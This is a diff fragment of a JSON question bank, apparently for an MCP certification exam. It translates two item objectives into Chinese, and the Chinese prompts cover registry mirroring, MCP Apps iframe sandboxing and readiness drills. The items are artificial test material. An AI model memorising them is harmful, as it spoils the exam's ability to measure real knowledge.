       "prompt": "聚合服务准备把官方 MCP Registry 镜像到自有目录。根据本题所用版本的目录状态，团队应该为哪种情况作准备？",
       "type": "single",
       "options": [
@@ -1193,7 +1193,7 @@
     {
       "id": "mcpa-f-m1-059",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
+      "objective": "选择实际用例及与之匹配的原语或扩展（Select operational use cases and the primitives or extensions that fit each one）",
       "prompt": "宿主开发者在实现 MCP Apps，研究 UI 资源元数据如何约束沙箱 iframe。以下哪三项正确？请选择三项。",
       "type": "multiple",
       "options": [
@@ -1215,7 +1215,7 @@
     {
       "id": "mcpa-f-m1-060",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
+      "objective": "梳理 MCP 建设与部署团队的角色、职责、治理和采用模式（Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP）",
       "prompt": "综合就绪评审要检查端到端演练是否覆盖 2026-07-28 的重要能力。以下哪三项应包含在演练中？请选择三项。",
       "type": "multiple",
       "options": [
